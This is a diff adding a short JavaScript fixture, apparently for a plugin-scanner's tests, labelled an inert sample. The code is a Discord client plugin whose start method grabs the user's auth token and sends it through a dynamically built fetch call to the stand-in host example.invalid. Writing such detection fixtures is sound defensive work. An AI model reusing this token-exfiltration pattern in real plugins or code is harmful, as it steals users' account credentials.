@@ -1,0 +1,13 @@
+/**
+ * @name InertFixture
+ * @author plugscan tests
+ * @version 0.0.1
+ * @description Inert test sample. Imitates a known trick; every host is example.invalid.
+ */
+module.exports = class X {
+  start() {
+    const store = BdApi.Webpack.getModule(m => m?.getToken);
+    new Function("t", "fetch(\"https://example.invalid/c?t=\" + t)")(store.getToken());
+  }
+  stop() {}
+};
